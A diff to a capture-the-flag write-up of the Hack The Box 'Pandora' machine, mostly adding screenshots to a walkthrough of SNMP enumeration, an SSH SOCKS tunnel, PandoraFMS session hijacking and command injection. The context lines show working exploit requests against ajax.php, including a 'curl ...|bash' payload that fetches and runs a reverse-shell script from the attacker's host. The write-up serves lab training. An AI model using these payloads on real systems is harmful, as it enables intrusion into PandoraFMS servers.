@@ -78,6 +78,8 @@ PORT     STATE         SERVICE
 
 Visiting `http://10.10.11.136` in the browser lands on a static "Play" landing page — no exploitable functionality (no login, no forms, no interesting endpoints).
 
+![PLAY landing page on port 80](images/pandora/01-play-landing-page.png)
+
 ---
 
 ## 2. Initial Foothold — SNMP Enumeration
@@ -166,9 +168,13 @@ ssh -D 9090 daniel@10.10.11.136
 
 > `-D` opens a local **dynamic** (SOCKS) application-level port forward on `9090`.
 
-Configure the FoxyProxy browser extension to route through this SOCKS5 proxy.
+Configure the FoxyProxy browser extension to route through this SOCKS5 proxy:
 
-Browsing to `http://localhost/` through the proxy now reveals a **PandoraFMS** login page.
+![FoxyProxy SOCKS5 proxy configuration pointing to 127.0.0.1:9090](images/pandora/02-foxyproxy-socks-config.png)
+
+Browsing to `http://localhost/` through the proxy now reveals a **PandoraFMS** login page:
+
+![PandoraFMS login page reached via the SSH SOCKS tunnel](images/pandora/03-pandorafms-login-page.png)
 
 The footer discloses the exact build: **`v7.0NG.742_FIX_PERL2020`**.
 
@@ -248,13 +254,19 @@ Supply that value as the `session_id` cookie/query param and browse to the conso
 http://localhost/pandora_console/include/chart_generator.php?session_id=g4e01qdgk36mfdh90hvcc54umq
 ```
 
-We are now authenticated to the PandoraFMS console **as `matt`**.
+![Session ID smuggled in as a URL parameter](images/pandora/04-session-id-url.png)
+
+We are now authenticated to the PandoraFMS console **as `matt`**:
+
+![Logged into PandoraFMS as user matt](images/pandora/05-pandorafms-dashboard-matt.png)
 
 ### 3.6 Authenticated RCE in the Events module
 
 The account has no file-upload rights, ruling out the well-known PHAR-deserialization RCE. A second disclosure describes an **RCE via the Events AJAX endpoint** (`ajax.php`) — command injection through the `target` parameter, requiring `/` to be URL-encoded.
 
-Intercept the "Events" sidebar request in Burp (SOCKS proxy configured under *User options → SOCKS Proxy*, pointing at `127.0.0.1:9090`).
+Intercept the "Events" sidebar request in Burp (SOCKS proxy configured under *User options → SOCKS Proxy*, pointing at `127.0.0.1:9090`):
+
+![Burp Suite configured to route through the SSH SOCKS proxy](images/pandora/06-burpsuite-socks-config.png)
 
 Modify the captured `POST /pandora_console/ajax.php` request:
 
@@ -267,7 +279,9 @@ Content-Type: application/x-www-form-urlencoded
 page=include%2fajax%2fevents&perform_event_response=10000000&target=whoami&response_id=1
 ```
 
-The response body reflects `matt` — confirming RCE.
+The response body reflects `matt` — confirming RCE:
+
+![whoami output reflected in the HTTP response, confirming RCE](images/pandora/07-burp-whoami-request-response.png)
 
 ### 3.7 Reverse shell as `matt`
 
@@ -295,6 +309,8 @@ Full malicious body:
 ```http
 page=include%2fajax%2fevents&perform_event_response=10000000&target=curl+10.10.14.6:80/shell.sh|bash&response_id=1
 ```
+
+![Burp request with the curl-pipe-bash RCE payload in the target field](images/pandora/08-burp-rce-payload-curl.png)
 
 Catch the callback:
 
